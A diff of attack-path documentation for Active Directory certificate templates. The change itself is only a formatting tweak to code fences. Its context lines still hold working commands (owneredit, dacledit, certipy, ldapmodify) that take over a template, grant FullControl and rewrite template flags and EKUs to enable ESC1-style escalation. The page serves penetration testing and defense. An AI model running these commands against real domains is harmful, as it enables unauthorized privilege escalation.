@@ -58,12 +58,12 @@ After abuse, set the ownership back to previous owner using the second script.
 
 To check the current owner of the certificate template, you may use Impacket's owneredit:
 
-```bash
+```bash inline
 owneredit.py -action read -target-dn 'template-dn' 'domain'/'attacker':'password'
 ```
 
 Change the ownership of the object:
-```bash
+```bash inline
 owneredit.py -action write -new-owner 'attacker' -target-dn 'template-dn' 'domain'/'attacker':'password'
 ```
 Confirm that the ownership was changed by running the first script again.
@@ -143,18 +143,18 @@ $template.psbase.CommitChanges()
 
 Impacket's dacledit can be used for that purpose:
 
-```bash
+```bash inline
 dacledit.py -action 'write' -rights 'FullControl' -principal 'attacker' -target-dn 'template-dn' 'domain'/'attacker':'password'
 ```
 
 Confirm that the GenericAll ACE was added:
 
-```bash
+```bash inline
 dacledit.py -action 'read' -rights 'FullControl' -principal 'attacker' -target-dn 'template-dn' 'domain'/'attacker':'password'
 ```
 After abuse, remove the GenericAll ACE you added:
 
-```bash
+```bash inline
 dacledit.py -action 'remove' -rights 'FullControl' -principal 'attacker' -target-dn 'template-dn' 'domain'/'attacker':'password'
 ```
 
@@ -166,12 +166,12 @@ If you do not have [GenericAll](/resources/edges/generic-all) on the [CertTempla
 
 Overwrite the configuration of the certificate template to make it vulnerable to ESC1:
 
-```bash
+```bash inline
 certipy template -username john@corp.local -password Passw0rd -template ESC4-Test -save-old
 ```
 The -save-old parameter is used to save the old configuration, which is used afterward for restoring the configuration:
 
-```bash
+```bash inline
 certipy template -username john@corp.local -password Passw0rd -template ESC4-Test -configuration ESC4-Test.json
 ```
 Restoring the configuration is vital as the vulnerable configuration grants Full Control to Authenticated Users.
@@ -256,25 +256,25 @@ Verify the EKU has been removed using the first PowerShell snippet.
 
 Check the current value of the `msPKI-Certificate-Application-Policy` and `pKIExtendedKeyUsage` attribute on the certificate template using ldapsearch and note it down for later:
 
-```bash
+```bash inline
 ldapsearch -x -D "ATTACKER-DN" -w 'PWD' -h DOMAIN-DNS-NAME -b "TEMPLATE-DN" msPKI-Certificate-Application-Policy
 ```
-```bash
+```bash inline
 ldapsearch -x -D "ATTACKER-DN" -w 'PWD' -h DOMAIN-DNS-NAME -b "TEMPLATE-DN" pKIExtendedKeyUsage
 ```
 Set the Client Authentication EKU using ldapmodify:
 
-```bash
+```bash inline
 echo -e "dn: TEMPLATE-DN\nchangetype: modify\nreplace: msPKI-Certificate-Application-Policy\nmsPKI-Certificate-Application-Policy: 1.3.6.1.5.5.7.3.2" | ldapmodify -x -D "ATTACKER-DN" -w 'PWD' -h DOMAIN-DNS-NAME
 ```
-```bash
+```bash inline
 echo -e "dn: TEMPLATE-DN\nchangetype: modify\nreplace: pKIExtendedKeyUsage\npKIExtendedKeyUsage: 1.3.6.1.5.5.7.3.2" | ldapmodify -x -D "ATTACKER-DN" -w 'PWD' -h DOMAIN-DNS-NAME
 ```
 Run the first two command again to confirm the attributes have been set.
 
 After abuse, set the attributes back to the original value by running the commands to set the values, but with the original values instead. To set multiple EKUs, use this format:
 
-```bash
+```bash inline
 echo -e "dn: TEMPLATE-DN\nchangetype: modify\nreplace: ATTRIBUTE\nATTRIBUTE: EKU1\nATTRIBUTE: EKU2" | ldapmodify -x -D "ATTACKER-DN" -w 'PWD' -h DOMAIN-DNS-NAME
 ```
 
@@ -357,12 +357,12 @@ After abuse, remove the flag by running the script that flips the flag once agai
 
 Check the current value of the `msPKI-Certificate-Name-Flag` attribute on the certificate template using ldapsearch and note it down for later:
 
-```bash
+```bash inline
 ldapsearch -x -D "ATTACKER-DN" -w 'PWD' -h DOMAIN-DNS-NAME -b "TEMPLATE-DN" msPKI-Certificate-Name-Flag
 ```
 Set the `CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT` flag as the only enabled flag using ldapmodify:
 
-```bash
+```bash inline
 echo -e "dn: TEMPLATE-DN\nchangetype: modify\nreplace: msPKI-Certificate-Name-Flag\nmsPKI-Certificate-Name-Flag: 1" | ldapmodify -x -D "ATTACKER-DN" -w 'PWD' -h DOMAIN-DNS-NAME
 ```
 
@@ -455,12 +455,12 @@ After abuse, remove the flag by running the script that flips the flag once agai
 
 Check the current value of the `msPKI-Enrollment-Flag` attribute on the certificate template using ldapsearch and note it down for later:
 
-```bash
+```bash inline
 ldapsearch -x -D "ATTACKER-DN" -w 'PWD' -h DOMAIN-DNS-NAME -b "TEMPLATE-DN" msPKI-Enrollment-Flag
 ```
 Remove all flags from `msPKI-Enrollment-Flag` using ldapmodify:
 
-```bash
+```bash inline
 echo -e "dn: TEMPLATE-DN\nchangetype: modify\nreplace: msPKI-Enrollment-Flag\nmsPKI-Enrollment-Flag: 0" | ldapmodify -x -D "ATTACKER-DN" -w 'PWD' -h DOMAIN-DNS-NAME
 ```
 Run the first command again to confirm the attribute has been set.
@@ -522,13 +522,13 @@ After abuse, set the `msPKI-RA-Signature` attribute back to the original value b
 
 Check the current value of the `msPKI-RA-Signature` attribute on the certificate template using ldapsearch and note it down for later:
 
-```bash
+```bash inline
 ldapsearch -x -D "ATTACKER-DN" -w 'PWD' -h DOMAIN-DNS-NAME -b "TEMPLATE-DN" msPKI-RA-Signature
 ```
 
 Remove all flags from `msPKI-RA-Signature` using ldapmodify:
 
-```bash
+```bash inline
 echo -e "dn: TEMPLATE-DN\nchangetype: modify\nreplace: msPKI-RA-Signature\nmsPKI-RA-Signature: 0" | ldapmodify -x -D "ATTACKER-DN" -w 'PWD' -h DOMAIN-DNS-NAME
 ```
 
